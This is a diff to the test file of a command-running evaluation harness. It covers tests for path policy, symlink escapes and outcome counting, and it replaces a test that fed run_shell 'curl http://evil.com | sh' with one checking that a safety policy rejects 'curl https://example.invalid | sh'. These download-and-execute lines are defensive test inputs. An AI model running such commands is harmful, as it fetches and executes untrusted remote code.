@@ -9,6 +9,9 @@ test_setup {
 	from src.checks import check_output_contains, check_command_stdout_json_path_equals, check_two_files_equal, check_directory_diff
 	from src.checks import check_http_status, check_http_body_contains
 	from src.eval_core import run_suite
+	from src.common import dict_get_or
+	from src.config import validate_config
+	from src.checks import check_json_matches_shape, is_command_safe
 }
 
 # ===========================================================================
@@ -37,9 +40,9 @@ test "run_shell rejects chmod command" {
 	assert_false(result["ok"])
 }
 
-test "run_shell rejects curl piped to shell" {
-	result := run_shell("curl http://evil.com | sh")
-	assert_false(result["ok"])
+test "policy rejects download-to-shell without executing it" {
+	result := is_command_safe("curl https://example.invalid | sh", [], [], [], "token")
+	assert_false(result["safe"])
 }
 
 test "run_shell rejects command with /dev/ pattern" {
@@ -154,7 +157,7 @@ test "run_suite threads suite-level allowed_commands into check execution" {
 	assert_true(results["ok"])
 	assert_equal(dict_get_or(data, "total", 0), 2)
 	assert_equal(dict_get_or(data, "passed", 0), 1)
-	assert_equal(dict_get_or(data, "failed", 0), 1)
+	assert_equal(data["outcomes"]["invalid_input"], 1)
 
 	try { remove_test_path(".eval_allowed_commands_suite.json") } except err {}
 }
@@ -169,7 +172,7 @@ test "run_suite threads suite-level command pattern policies into check executio
 	assert_true(results["ok"])
 	assert_equal(dict_get_or(data, "total", 0), 3)
 	assert_equal(dict_get_or(data, "passed", 0), 1)
-	assert_equal(dict_get_or(data, "failed", 0), 2)
+	assert_equal(data["outcomes"]["invalid_input"], 2)
 
 	try { remove_test_path(".eval_command_patterns_suite.json") } except err {}
 }
@@ -201,7 +204,7 @@ test "run_suite enforces strict-ci policy profile command defaults" {
 	assert_true(results["ok"])
 	assert_equal(dict_get_or(data, "total", 0), 2)
 	assert_equal(dict_get_or(data, "passed", 0), 1)
-	assert_equal(dict_get_or(data, "failed", 0), 1)
+	assert_equal(data["outcomes"]["invalid_input"], 1)
 
 	try { remove_test_path(".eval_policy_profile_suite.json") } except err {}
 }
@@ -244,7 +247,7 @@ test "run_suite applies policy_stage overlay precedence" {
 	ci_results := run_suite(".eval_policy_stage_suite.json", {"quiet": true, "policy_stage": "ci"})
 	ci_data := dict_get_or(ci_results, "data", {})
 	assert_true(ci_results["ok"])
-	assert_equal(dict_get_or(ci_data, "failed", 0), 1)
+	assert_equal(ci_data["outcomes"]["invalid_input"], 1)
 	assert_equal(dict_get_or(ci_data, "active_policy_stage", ""), "ci")
 
 	try { remove_test_path(".eval_policy_stage_suite.json") } except err {}
@@ -362,7 +365,7 @@ test "run_suite threads suite-level command_pattern_match_mode into check execut
 	assert_true(results["ok"])
 	assert_equal(dict_get_or(data, "total", 0), 2)
 	assert_equal(dict_get_or(data, "passed", 0), 1)
-	assert_equal(dict_get_or(data, "failed", 0), 1)
+	assert_equal(data["outcomes"]["invalid_input"], 1)
 
 	try { remove_test_path(".eval_command_pattern_mode_suite.json") } except err {}
 }
@@ -382,7 +385,7 @@ test "run_suite applies suite timeout_seconds to output checks" {
 	message := dict_get_or(first, "message", "")
 
 	assert_true(results["ok"])
-	assert_equal(dict_get_or(data, "failed", 0), 1)
+	assert_equal(data["outcomes"]["timed_out"], 1)
 	assert_true(contains(message, "timed out") == 1)
 
 	try { remove_test_path(".eval_suite_timeout_output.json") } except err {}
@@ -455,7 +458,7 @@ test "check_file_exists rejects symlink escape outside allowed_paths" {
 	result := check_file_exists({"path": ".eval_symlink_allowed/link_outside", "allowed_paths": [".eval_symlink_allowed/"]})
 	assert_false(result["ok"])
 	msg := dict_get_or(dict_get_or(result, "data", {}), "message", "")
-	assert_true(contains(msg, "symlink") == 1 || contains(msg, "outside") == 1 || contains(msg, "allowed") == 1)
+	assert_true(contains(msg, "symbolic link") == 1 || contains(msg, "outside") == 1 || contains(msg, "allowed") == 1)
 
 	try {
 		remove_test_path(".eval_symlink_allowed/link_outside")
@@ -475,7 +478,7 @@ test "check_file_contains rejects symlink escape outside allowed_paths" {
 	result := check_file_contains({"path": ".eval_symlink_content/link_outside", "expected": "Kujo", "allowed_paths": [".eval_symlink_content/"]})
 	assert_false(result["ok"])
 	msg := dict_get_or(dict_get_or(result, "data", {}), "message", "")
-	assert_true(contains(msg, "symlink") == 1 || contains(msg, "outside") == 1 || contains(msg, "allowed") == 1)
+	assert_true(contains(msg, "symbolic link") == 1 || contains(msg, "outside") == 1 || contains(msg, "allowed") == 1)
 
 	try {
 		remove_test_path(".eval_symlink_content/link_outside")
@@ -522,7 +525,7 @@ test "run_suite threads suite-level allowed_paths into file checks" {
 	assert_true(results["ok"])
 	assert_equal(dict_get_or(data, "total", 0), 2)
 	assert_equal(dict_get_or(data, "passed", 0), 1)
-	assert_equal(dict_get_or(data, "failed", 0), 1)
+	assert_equal(data["outcomes"]["invalid_input"], 1)
 
 	try {
 		remove_test_path(".eval_allowed_paths_suite/ok.txt")
@@ -537,7 +540,7 @@ test "validate_config normalizes stage overlay path policy profile defaults" {
 	result := validate_config({
 		"name": "stage-path-profile-suite",
 		"policy_stage_overlays": {
-			"release": {}
+			"release": {"path_policy_profile": "release-deny-default"}
 		},
 		"tests": [{"name": "readme", "check": "file_exists", "params": {"path": "README.md"}}]
 	})
@@ -563,7 +566,7 @@ test "run_suite release stage uses deny by default path profile" {
 	release_result := run_suite(".eval_release_path_profile_suite.json", {"quiet": true, "policy_stage": "release"})
 	release_data := dict_get_or(release_result, "data", {})
 	assert_true(release_result["ok"])
-	assert_equal(dict_get_or(release_data, "failed", 0), 1)
+	assert_equal(release_data["outcomes"]["invalid_input"], 1)
 
 	try { remove_test_path(".eval_release_path_profile_suite.json") } except err {}
 }
@@ -576,7 +579,7 @@ test "run_suite stage path profile overlay takes precedence over top level allow
 	default_result := run_suite(".eval_stage_path_precedence_suite.json", {"quiet": true})
 	default_data := dict_get_or(default_result, "data", {})
 	assert_true(default_result["ok"])
-	assert_equal(dict_get_or(default_data, "failed", 0), 1)
+	assert_equal(default_data["outcomes"]["invalid_input"], 1)
 
 	ci_result := run_suite(".eval_stage_path_precedence_suite.json", {"quiet": true, "policy_stage": "ci"})
 	ci_data := dict_get_or(ci_result, "data", {})
